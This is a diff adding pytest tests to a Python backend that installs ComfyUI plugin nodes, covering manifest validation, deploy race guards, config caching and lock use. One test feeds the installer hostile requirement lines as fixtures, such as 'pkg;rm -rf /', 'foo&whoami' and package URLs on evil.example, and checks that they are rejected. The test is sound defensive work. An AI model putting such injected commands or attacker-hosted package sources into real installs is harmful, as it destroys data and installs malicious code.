@@ -1,4 +1,5 @@
 import json
+import threading
 import time
 from pathlib import Path
 
@@ -15,7 +16,7 @@ from comfy_backend.plugins import (
     detect_plugin_conflicts,
     resolve_repo_source,
 )
-from comfy_backend.schema import Mappings, Problem
+from comfy_backend.schema import Mappings, PluginDeployRequest, Problem
 from comfy_backend.store import Store
 from comfy_backend.worker import Worker
 
@@ -508,3 +509,197 @@ def test_worker_plugin_node_install_is_safe_and_never_runs_install_py(tmp_path):
     merged = json.loads(settings_path.read_text(encoding="utf-8"))
     assert merged["Existing.Preference"] == "user-custom"
     assert merged["Comfy.ConfirmClear"] is False
+
+
+def test_manifest_tag_length_validation():
+    ok = make_sample_manifest()
+    ok["tags"] = ["a", "x" * 32]
+    assert PluginManifest.model_validate(ok).tags == ["a", "x" * 32]
+
+    for bad_tags in ([""], ["   "], ["x" * 33]):
+        bad = make_sample_manifest()
+        bad["tags"] = bad_tags
+        with pytest.raises(Exception):
+            PluginManifest.model_validate(bad)
+
+
+def test_worker_plugin_requirements_rejects_forbidden_tokens_and_uses_safe_git_hooks(tmp_path):
+    root = tmp_path / "work"
+    root.mkdir()
+    comfy = root / "ComfyUI"
+    comfy.mkdir()
+    constraints = root / "constraints.txt"
+    constraints.write_text("torch==2.5.0\n", encoding="utf-8")
+
+    worker = Worker(
+        root,
+        {
+            "session_id": "11111111-1111-1111-1111-111111111111",
+            "gpu": "L4",
+            "max_runtime_minutes": 60,
+            "idle_minutes": 20,
+            "plugin_nodes": [
+                {
+                    "name": "NodePinned",
+                    "repo": "https://github.com/example/NodePinned",
+                    "commit": PINNED_SHA,
+                    "install_requirements": True,
+                    "requirements_file": "requirements.txt",
+                    "pip": ["einops>=0.7.0", "pkg;rm -rf /"],
+                },
+                {
+                    "name": "NodeRef",
+                    "repo": "https://github.com/example/NodeRef",
+                    "ref": "v1.0",
+                    "install_requirements": False,
+                },
+                {
+                    "name": "NodeDefault",
+                    "repo": "https://github.com/example/NodeDefault",
+                    "install_requirements": False,
+                },
+            ],
+            "plugin_extra_pip": ["omegaconf>=2.3.0", "bad@https://evil.example/a.whl"],
+        },
+    )
+    worker.uv = "/usr/bin/uv"
+    commands = []
+
+    def fake_run(args, seconds, message, capture=False, cwd=None, log_name=None):
+        cmd = [str(a) for a in args]
+        commands.append(cmd)
+        if len(cmd) >= 4 and cmd[0] == "git" and cmd[3] == "checkout":
+            dest = Path(cmd[2])
+            (dest / "requirements.txt").write_text(
+                "\n".join(
+                    [
+                        "# comment",
+                        "scipy>=1.11",
+                        "torch>=2.5",
+                        "triton==3.0",
+                        "--extra-index-url https://evil.example/simple",
+                        "foo -e /tmp/evil",
+                        "-r other.txt",
+                        "foo;rm -rf /",
+                        "foo&whoami",
+                        "foo|cat",
+                        "foo`id`",
+                        "foo$HOME",
+                        "foo\\bar",
+                        "git+https://evil.example/pkg.git",
+                        "evil @ https://evil.example/pkg.whl",
+                    ]
+                )
+                + "\n",
+                encoding="utf-8",
+            )
+        return b""
+
+    worker.run = fake_run
+    worker.install_plugin_nodes(comfy, root / "venv" / "bin" / "python", constraints)
+
+    reqs = (root / "plugin-requirements.txt").read_text(encoding="utf-8").splitlines()
+    assert reqs == ["omegaconf>=2.3.0", "scipy>=1.11", "einops>=0.7.0"]
+
+    git_net_cmds = [c for c in commands if c[0] == "git" and ("clone" in c or "fetch" in c)]
+    assert len(git_net_cmds) == 3
+    for cmd in git_net_cmds:
+        assert "-c" in cmd and "core.hooksPath=/dev/null" in cmd
+
+
+def test_plugin_deploy_concurrent_race_guard(tmp_path):
+    store = Store(tmp_path / "state")
+    drive = RichStubDrive()
+    colab = StubColab()
+    ctl = Controller(store, Accounts(), drive, colab, StubBroker())
+    manifest = make_sample_manifest()
+    ctl._save_plugins(
+        {
+            "starter-pack": {
+                "id": "starter-pack",
+                "enabled": True,
+                "source_url": "https://github.com/demo/starter",
+                "manifest_url": "https://raw.githubusercontent.com/demo/starter/main/xicolab-plugin.json",
+                "raw_base": "https://raw.githubusercontent.com/demo/starter/main",
+                "provider": "github",
+                "manifest": manifest,
+            }
+        }
+    )
+
+    # Simulate another thread inserting an active deploy job between first lock and second lock
+    orig_status = ctl.google.status
+
+    def racy_status():
+        ctl.plugin_jobs["otherjob"] = {"id": "otherjob", "state": "queued", "at": time.time()}
+        return orig_status()
+
+    ctl.google.status = racy_status
+    with pytest.raises(Problem) as exc:
+        ctl.plugin_deploy("starter-pack", PluginDeployRequest())
+    assert exc.value.code == "plugin_deploy_busy"
+    assert exc.value.status == 409
+    assert list(ctl.plugin_jobs) == ["otherjob"]
+
+
+def test_cache_plugin_node_configs_preserves_existing_on_fetch_failure(tmp_path):
+    store = Store(tmp_path / "state")
+    ctl = Controller(store, Accounts(), RichStubDrive(), StubColab(), StubBroker())
+    manifest = PluginManifest.model_validate(make_sample_manifest())
+    source = resolve_repo_source("https://github.com/demo/starter")
+
+    existing = store.path / "plugin-configs" / "starter-pack" / "ComfyUI-Demo-Node" / "config" / "preset.json"
+    existing.parent.mkdir(parents=True, exist_ok=True)
+    existing.write_text('{"version": "old"}', encoding="utf-8")
+
+    def failing_fetcher(url, max_bytes):
+        raise Problem("plugin_fetch_failed", "boom", 502)
+
+    ctl.plugin_fetcher = failing_fetcher
+    with pytest.raises(Problem):
+        ctl._cache_plugin_node_configs(manifest, source, source.raw_bases[0])
+
+    # Existing cached config remains intact and no temp sibling dirs left behind
+    assert existing.read_text(encoding="utf-8") == '{"version": "old"}'
+    leftover = [p for p in (store.path / "plugin-configs").iterdir() if p.name.startswith(".")]
+    assert leftover == []
+
+
+def test_ensure_plugin_folders_runs_drive_calls_outside_controller_lock(tmp_path):
+    store = Store(tmp_path / "state")
+    drive = RichStubDrive()
+    ctl = Controller(store, Accounts(), drive, StubColab(), StubBroker())
+    ctl.mappings(
+        Mappings.model_validate(
+            {
+                "folders": {
+                    "logs": {"folder_id": "SharedRoot001", "relative": "logs"},
+                    "loras": {"folder_id": "SharedRoot001", "relative": "models/loras"},
+                }
+            }
+        )
+    )
+    manifest = PluginManifest.model_validate(make_sample_manifest())
+    lock_free_observations = []
+    orig_ensure = drive.ensure_folder_path
+
+    def checking_ensure(root_id, rel):
+        result = {}
+
+        def probe():
+            acquired = ctl.lock.acquire(blocking=False)
+            result["free"] = acquired
+            if acquired:
+                ctl.lock.release()
+
+        t = threading.Thread(target=probe)
+        t.start()
+        t.join(timeout=2)
+        lock_free_observations.append(result["free"])
+        return orig_ensure(root_id, rel)
+
+    drive.ensure_folder_path = checking_ensure
+    new_cfg, created = ctl._ensure_plugin_folders(manifest, auto_create=True)
+    assert set(created) == {"input", "vae", "workflows"}
+    assert "vae" in new_cfg.folders
+    assert lock_free_observations and all(lock_free_observations)
